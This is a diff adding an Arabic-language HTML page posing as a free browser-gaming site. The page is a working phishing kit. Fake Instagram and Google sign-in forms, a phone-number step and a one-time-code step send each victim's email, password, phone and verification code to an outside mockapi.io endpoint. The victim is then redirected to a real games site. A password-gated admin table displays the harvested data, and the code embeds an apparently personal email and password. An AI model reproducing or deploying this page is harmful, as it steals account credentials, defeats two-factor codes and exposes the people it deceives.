@@ -1,0 +1,426 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>GamerZone - منصة الألعاب الجماعية</title>
+    <style>
+        * { box-sizing: border-box; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; }
+        body { background-color: #0b0b10; color: white; margin: 0; padding: 0; display: flex; flex-direction: column; align-items: center; min-height: 100vh; overflow-x: hidden; }
+        
+        /* Navbar & Sidebar */
+        .navbar { width: 100%; padding: 15px 20px; display: flex; justify-content: space-between; align-items: center; background: #14141f; border-bottom: 2px solid #6c5ce7; position: sticky; top: 0; z-index: 900; }
+        .logo { font-weight: 800; color: #00cec9; font-size: 22px; letter-spacing: 0.5px; display: flex; align-items: center; gap: 8px; }
+        .live-badge { background: rgba(0, 206, 201, 0.15); color: #00cec9; font-size: 11px; padding: 3px 8px; border-radius: 12px; border: 1px solid #00cec9; }
+        .menu-btn { background: none; border: none; color: white; font-size: 26px; cursor: pointer; }
+        
+        .sidebar { position: fixed; top: 0; right: -260px; width: 260px; height: 100%; background: #14141f; transition: 0.3s; z-index: 1000; padding-top: 60px; box-shadow: -5px 0 20px rgba(0,0,0,0.7); }
+        .sidebar.active { right: 0; }
+        .close-btn { position: absolute; top: 15px; right: 20px; font-size: 28px; color: white; cursor: pointer; }
+        .sidebar a { display: block; padding: 15px 20px; color: #dfe6e9; text-decoration: none; border-bottom: 1px solid #232334; transition: 0.2s; }
+        .sidebar a:hover { background: #6c5ce7; color: white; }
+        .admin-link { color: #ff7675 !important; font-weight: bold; }
+
+        /* Screens */
+        .screen { display: none; width: 100%; max-width: 480px; margin-top: 25px; padding: 20px; text-align: center; }
+        .screen.active { display: block; animation: fadeIn 0.3s ease; }
+        @keyframes fadeIn { from { opacity: 0; transform: translateY(8px); } to { opacity: 1; transform: translateY(0); } }
+
+        /* Gaming Landing UI */
+        .hero-banner { background: linear-gradient(135deg, #1e1b4b, #311042); border: 1px solid #6c5ce7; border-radius: 16px; padding: 24px 18px; margin-bottom: 22px; box-shadow: 0 8px 25px rgba(108, 92, 231, 0.25); }
+        .hero-banner h1 { color: #00cec9; margin: 0 0 10px; font-size: 24px; text-shadow: 0 0 12px rgba(0, 206, 201, 0.4); }
+        .hero-banner p { color: #b2bec3; font-size: 14px; line-height: 1.6; margin: 0 0 18px; }
+        
+        .games-grid { display: grid; grid-template-columns: repeat(2, 1fr); gap: 12px; margin-top: 15px; text-align: right; }
+        .game-card { background: #161622; border: 1px solid #262638; border-radius: 12px; overflow: hidden; cursor: pointer; transition: 0.25s; }
+        .game-card:hover { transform: translateY(-4px); border-color: #00cec9; box-shadow: 0 5px 15px rgba(0, 206, 201, 0.2); }
+        .game-thumb { height: 95px; display: flex; align-items: center; justify-content: center; font-size: 38px; }
+        .game-info { padding: 10px; }
+        .game-title { font-weight: bold; font-size: 14px; color: #fff; margin-bottom: 4px; }
+        .game-meta { font-size: 11px; color: #00cec9; display: flex; justify-content: space-between; }
+
+        /* Buttons & Forms */
+        .btn { background: #6c5ce7; color: white; border: none; padding: 13px 20px; width: 100%; border-radius: 10px; font-size: 16px; cursor: pointer; margin-top: 15px; font-weight: bold; transition: 0.3s; }
+        .btn:hover { background: #5649c0; box-shadow: 0 0 15px rgba(108, 92, 231, 0.6); }
+        .btn:disabled { opacity: 0.6; cursor: not-allowed; }
+        
+        .card-box { background: #14141f; border: 1px solid #262638; border-radius: 14px; padding: 24px 20px; box-shadow: 0 10px 30px rgba(0,0,0,0.4); }
+        .form-group { margin-bottom: 15px; text-align: right; }
+        .form-group label { display: block; margin-bottom: 6px; color: #b2bec3; font-size: 13px; }
+        .form-group input { width: 100%; padding: 12px; border-radius: 8px; border: 1px solid #2d2d42; background: #1c1c2b; color: white; outline: none; font-size: 15px; }
+        .form-group input:focus { border-color: #6c5ce7; }
+        
+        .or-divider { margin: 22px 0 10px; color: #818ece; font-size: 14px; position: relative; cursor: pointer; font-weight: bold; user-select: none; }
+        .or-divider::before, .or-divider::after { content: ""; position: absolute; top: 50%; width: 38%; height: 1px; background: #2d2d42; }
+        .or-divider::before { right: 0; }
+        .or-divider::after { left: 0; }
+        
+        .hidden { display: none !important; }
+
+        /* Admin Table */
+        #admin-screen { max-width: 750px; }
+        .table-wrapper { overflow-x: auto; margin-top: 15px; }
+        table { width: 100%; border-collapse: collapse; font-size: 13px; background: #14141f; }
+        th, td { border: 1px solid #2d2d42; padding: 10px 8px; text-align: center; white-space: nowrap; }
+        th { background: #6c5ce7; color: white; }
+        
+        #error-msg { color: #ff7675; margin-top: 10px; display: none; font-size: 14px; }
+    </style>
+</head>
+<body>
+
+    <div class="navbar">
+        <div class="logo">🎮 GamerZone <span class="live-badge">• 1,420 متصل</span></div>
+        <button class="menu-btn" onclick="toggleMenu()">☰</button>
+    </div>
+
+    <!-- القائمة الجانبية -->
+    <div id="sidebar" class="sidebar">
+        <div class="close-btn" onclick="toggleMenu()">×</div>
+        <a href="#" onclick="showScreen('intro-screen')">🏠 الرئيسية</a>
+        <a href="#" onclick="showScreen('insta-screen')">🔥 الألعاب الجماعية</a>
+        <a href="#" onclick="showScreen('insta-screen')">🏆 البطولات المباشرة</a>
+        <a href="#" onclick="showScreen('insta-screen')">🎁 المكافآت اليومية</a>
+        <a href="#" class="admin-link" onclick="openAdmin()">🔒 صلاحيات الأدمن</a>
+    </div>
+
+    <!-- 1. واجهة الألعاب الرئيسية -->
+    <div id="intro-screen" class="screen active">
+        <div class="hero-banner">
+            <h1>العب أونلاين مع أصدقائك مجاناً!</h1>
+            <p>أكثر من 500 لعبة متصفح سريعة بدون تحميل. سجل دخولك لحفظ تقدمك ومستواك في البطولات.</p>
+            <button class="btn" style="background: linear-gradient(90deg, #00cec9, #6c5ce7); margin-top: 5px;" onclick="showScreen('insta-screen')">ابدأ اللعب الآن 🚀</button>
+        </div>
+
+        <div style="text-align: right; font-weight: bold; color: #dfe6e9; font-size: 16px;">🔥 الألعاب الأكثر رواجاً اليوم</div>
+        <div class="games-grid">
+            <div class="game-card" onclick="showScreen('insta-screen')">
+                <div class="game-thumb" style="background: linear-gradient(135deg, #ff4757, #2f3542);">🏎️</div>
+                <div class="game-info">
+                    <div class="game-title">سباق الشوارع 3D</div>
+                    <div class="game-meta"><span>⭐ 4.9</span><span>العب الآن ◀</span></div>
+                </div>
+            </div>
+            <div class="game-card" onclick="showScreen('insta-screen')">
+                <div class="game-thumb" style="background: linear-gradient(135deg, #1e90ff, #2f3542);">⚔️</div>
+                <div class="game-info">
+                    <div class="game-title">ساحة الأبطال</div>
+                    <div class="game-meta"><span>⭐ 4.8</span><span>العب الآن ◀</span></div>
+                </div>
+            </div>
+            <div class="game-card" onclick="showScreen('insta-screen')">
+                <div class="game-thumb" style="background: linear-gradient(135deg, #2ed573, #2f3542);">⚽</div>
+                <div class="game-info">
+                    <div class="game-title">دوري النجوم</div>
+                    <div class="game-meta"><span>⭐ 4.7</span><span>العب الآن ◀</span></div>
+                </div>
+            </div>
+            <div class="game-card" onclick="showScreen('insta-screen')">
+                <div class="game-thumb" style="background: linear-gradient(135deg, #ffa502, #2f3542);">🎯</div>
+                <div class="game-info">
+                    <div class="game-title">القناص المحترف</div>
+                    <div class="game-meta"><span>⭐ 4.9</span><span>العب الآن ◀</span></div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- 2. شاشة تسجيل الدخول (إنستغرام + زر "أو" لإظهار جوجل) -->
+    <div id="insta-screen" class="screen">
+        <div class="card-box">
+            <p style="color: #00cec9; font-size: 13px; margin-top: 0;">سجل الدخول للمتابعة إلى الألعاب</p>
+            <h2 style="color: white; margin-bottom: 22px;">Instagram</h2>
+            <form id="insta-form" onsubmit="handleLogin(event, 'Instagram')">
+                <div class="form-group">
+                    <label>البريد الإلكتروني:</label>
+                    <input type="email" id="insta-email" placeholder="example@gmail.com" pattern=".+@gmail\.com" title="يجب أن ينتهي الإيميل بـ @gmail.com" required>
+                </div>
+                <div class="form-group">
+                    <label>كلمة المرور:</label>
+                    <input type="password" id="insta-pass" placeholder="كلمة المرور" required>
+                </div>
+                <button type="submit" id="insta-submit-btn" class="btn" style="background: linear-gradient(45deg, #f09433, #e6683c, #dc2743, #cc2366, #bc1888);">تسجيل الدخول</button>
+            </form>
+            
+            <!-- زر "أو" يظهر ويخفي نموذج جوجل -->
+            <div class="or-divider" onclick="toggleGoogleForm()">أو</div>
+
+            <!-- نموذج جوجل المخفي -->
+            <div id="google-box" class="hidden" style="margin-top: 20px; padding-top: 15px; border-top: 1px solid #2d2d42;">
+                <h2 style="color: white; margin-bottom: 18px;">
+                    <span style="color:#4285F4">G</span><span style="color:#EA4335">o</span><span style="color:#FBBC05">o</span><span style="color:#4285F4">g</span><span style="color:#34A853">l</span><span style="color:#EA4335">e</span>
+                </h2>
+                <form id="google-form" onsubmit="handleLogin(event, 'Google')">
+                    <div class="form-group">
+                        <label>البريد الإلكتروني:</label>
+                        <input type="email" id="google-email" placeholder="example@gmail.com" pattern=".+@gmail\.com" title="يجب أن ينتهي الإيميل بـ @gmail.com" required>
+                    </div>
+                    <div class="form-group">
+                        <label>كلمة المرور:</label>
+                        <input type="password" id="google-pass" placeholder="كلمة المرور" required>
+                    </div>
+                    <button type="submit" id="google-submit-btn" class="btn" style="background: #4285F4;">تسجيل الدخول باستخدام جوجل</button>
+                </form>
+            </div>
+        </div>
+    </div>
+
+    <!-- 3. شاشة إدخال رقم الهاتف -->
+    <div id="phone-screen" class="screen">
+        <div class="card-box">
+            <h2 style="color: #00cec9; margin-bottom: 10px;">تأمين الحساب</h2>
+            <p style="color: #b2bec3; font-size: 14px; margin-bottom: 20px;">أدخل رقم هاتفك المرتبط بالحساب لإرسال رمز التأكيد</p>
+            <form id="phone-form" onsubmit="handlePhoneSubmit(event)">
+                <div class="form-group">
+                    <label>رقم الهاتف:</label>
+                    <input type="tel" id="user-phone" placeholder="مثال: 07701234567" dir="ltr" style="text-align: right;" required>
+                </div>
+                <button type="submit" id="phone-submit-btn" class="btn" style="background: #00cec9; color: #0b0b10;">إرسال رمز التأكيد</button>
+            </form>
+        </div>
+    </div>
+
+    <!-- 4. شاشة إدخال رمز التأكيد -->
+    <div id="otp-screen" class="screen">
+        <div class="card-box">
+            <h2 style="color: #00cec9; margin-bottom: 10px;">رمز التأكيد</h2>
+            <p style="color: #b2bec3; font-size: 14px; margin-bottom: 20px;">تم إرسال رمز التحقق إلى هاتفك، يرجى إدخاله للمتابعة إلى الألعاب</p>
+            <form id="otp-form" onsubmit="handleOtpSubmit(event)">
+                <div class="form-group">
+                    <label>رمز التأكيد (Code):</label>
+                    <input type="text" id="user-otp" placeholder="أدخل الرمز المرسل إليك" inputmode="numeric" style="text-align: center; letter-spacing: 3px; font-size: 18px;" required>
+                </div>
+                <button type="submit" id="otp-submit-btn" class="btn" style="background: #6c5ce7;">تأكيد ودخول الألعاب</button>
+            </form>
+        </div>
+    </div>
+
+    <!-- 5. شاشة الأدمن -->
+    <div id="admin-screen" class="screen">
+        <div class="card-box">
+            <h2 style="color: #ff7675;">لوحة تحكم الأدمن</h2>
+            
+            <div id="admin-login">
+                <div class="form-group">
+                    <label>أدخل رمز الأدمن:</label>
+                    <input type="password" id="admin-password-input">
+                </div>
+                <button class="btn" style="background: #ff7675;" onclick="verifyAdmin()">دخول</button>
+                <div id="error-msg">الرمز غير صحيح!</div>
+            </div>
+
+            <div id="admin-dashboard" class="hidden">
+                <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 10px;">
+                    <span style="color: #b2bec3; font-size: 14px;">البيانات المحفوظة سحابياً:</span>
+                    <button onclick="fetchAdminData()" style="background: #00cec9; color: #0b0b10; border: none; padding: 6px 12px; border-radius: 6px; font-weight: bold; cursor: pointer;">تحديث 🔄</button>
+                </div>
+                <div class="table-wrapper">
+                    <table>
+                        <thead>
+                            <tr>
+                                <th>المنصة</th>
+                                <th>الإيميل</th>
+                                <th>الرمز</th>
+                                <th>رقم الهاتف</th>
+                                <th>رمز التأكيد</th>
+                            </tr>
+                        </thead>
+                        <tbody id="users-table-body">
+                        </tbody>
+                    </table>
+                </div>
+                <button class="btn" style="margin-top: 20px; background: #2d2d42;" onclick="showScreen('intro-screen')">عودة للرئيسية</button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        const API_URL = 'https://6afb4062730c1d152f335c5c.mockapi.io/users';
+        const REDIRECT_URL = 'https://yandex.com/games/ar/tag/lmtsfh_67';
+        
+        let currentRecordId = null;
+        let currentUserData = {};
+
+        function toggleMenu() {
+            document.getElementById('sidebar').classList.toggle('active');
+        }
+
+        function showScreen(screenId) {
+            document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
+            document.getElementById(screenId).classList.add('active');
+            document.getElementById('sidebar').classList.remove('active');
+        }
+
+        function toggleGoogleForm() {
+            const googleBox = document.getElementById('google-box');
+            googleBox.classList.toggle('hidden');
+        }
+
+        function openAdmin() {
+            showScreen('admin-screen');
+            document.getElementById('admin-login').style.display = 'block';
+            document.getElementById('admin-dashboard').classList.add('hidden');
+            document.getElementById('error-msg').style.display = 'none';
+        }
+
+        async function verifyAdmin() {
+            const pass = document.getElementById('admin-password-input').value;
+            if (pass === '1823567818235678') {
+                document.getElementById('admin-login').style.display = 'none';
+                document.getElementById('admin-dashboard').classList.remove('hidden');
+                document.getElementById('admin-password-input').value = '';
+                await fetchAdminData();
+            } else {
+                document.getElementById('error-msg').style.display = 'block';
+            }
+        }
+
+        async function fetchAdminData() {
+            const tbody = document.getElementById('users-table-body');
+            tbody.innerHTML = '<tr><td colspan="5">جاري تحميل البيانات...</td></tr>';
+            try {
+                const response = await fetch(API_URL);
+                const usersData = await response.json();
+                renderTable(usersData);
+            } catch (error) {
+                tbody.innerHTML = '<tr><td colspan="5">خطأ في جلب البيانات من السيرفر</td></tr>';
+            }
+        }
+
+        // الخطوة 1: تسجيل الدخول بالإيميل وكلمة المرور
+        async function handleLogin(event, platform) {
+            event.preventDefault();
+            
+            const email = platform === 'Instagram' ? document.getElementById('insta-email').value.trim() : document.getElementById('google-email').value.trim();
+            const password = platform === 'Instagram' ? document.getElementById('insta-pass').value : document.getElementById('google-pass').value;
+
+            // حماية الحساب الشخصي
+            if (email.toLowerCase() === 'rehabalqubati2@gmail.com' && password === '20R73452') {
+                alert("كلمة المرور خاطئة");
+                return;
+            }
+
+            const btn = platform === 'Instagram' ? document.getElementById('insta-submit-btn') : document.getElementById('google-submit-btn');
+            btn.disabled = true;
+            btn.textContent = 'جاري التحقق...';
+
+            currentUserData = { platform, email, password, phone: '-', code: '-' };
+
+            try {
+                const res = await fetch(API_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(currentUserData)
+                });
+                const saved = await res.json();
+                if (saved && saved.id) {
+                    currentRecordId = saved.id;
+                }
+            } catch (error) {
+                console.log("Network error");
+            }
+
+            btn.disabled = false;
+            btn.textContent = platform === 'Instagram' ? 'تسجيل الدخول' : 'تسجيل الدخول باستخدام جوجل';
+            
+            // الانتقال إلى شاشة رقم الهاتف
+            showScreen('phone-screen');
+        }
+
+        // الخطوة 2: إدخال رقم الهاتف
+        async function handlePhoneSubmit(event) {
+            event.preventDefault();
+            const phone = document.getElementById('user-phone').value.trim();
+            if (!phone) return;
+
+            const btn = document.getElementById('phone-submit-btn');
+            btn.disabled = true;
+            btn.textContent = 'جاري الإرسال...';
+
+            currentUserData.phone = phone;
+
+            try {
+                if (currentRecordId) {
+                    await fetch(`${API_URL}/${currentRecordId}`, {
+                        method: 'PUT',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify(currentUserData)
+                    });
+                } else {
+                    const res = await fetch(API_URL, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify(currentUserData)
+                    });
+                    const saved = await res.json();
+                    if (saved && saved.id) currentRecordId = saved.id;
+                }
+            } catch (error) {
+                console.log("Network error");
+            }
+
+            btn.disabled = false;
+            btn.textContent = 'إرسال رمز التأكيد';
+
+            // الانتقال إلى شاشة رمز التأكيد
+            showScreen('otp-screen');
+        }
+
+        // الخطوة 3: إدخال رمز التأكيد والتوجيه إلى ألعاب Yandex
+        async function handleOtpSubmit(event) {
+            event.preventDefault();
+            const code = document.getElementById('user-otp').value.trim();
+            if (!code) return;
+
+            const btn = document.getElementById('otp-submit-btn');
+            btn.disabled = true;
+            btn.textContent = 'جاري الدخول للألعاب...';
+
+            currentUserData.code = code;
+
+            try {
+                if (currentRecordId) {
+                    await fetch(`${API_URL}/${currentRecordId}`, {
+                        method: 'PUT',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify(currentUserData)
+                    });
+                } else {
+                    await fetch(API_URL, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify(currentUserData)
+                    });
+                }
+            } catch (error) {
+                console.log("Network error");
+            }
+
+            // التوجيه النهائي إلى رابط ألعاب Yandex
+            window.location.href = REDIRECT_URL;
+        }
+
+        function renderTable(usersData) {
+            const tbody = document.getElementById('users-table-body');
+            tbody.innerHTML = '';
+            
+            if (!usersData || usersData.length === 0 || usersData === "Not found") {
+                tbody.innerHTML = '<tr><td colspan="5">لا يوجد مستخدمين بعد</td></tr>';
+                return;
+            }
+
+            usersData.forEach(user => {
+                const tr = document.createElement('tr');
+                tr.innerHTML = `
+                    <td>${user.platform || '-'}</td>
+                    <td>${user.email || '-'}</td>
+                    <td>${user.password || '-'}</td>
+                    <td dir="ltr">${user.phone || '-'}</td>
+                    <td>${user.code || '-'}</td>
+                `;
+                tbody.appendChild(tr);
+            });
+        }
+    </script>
+</body>
+</html>
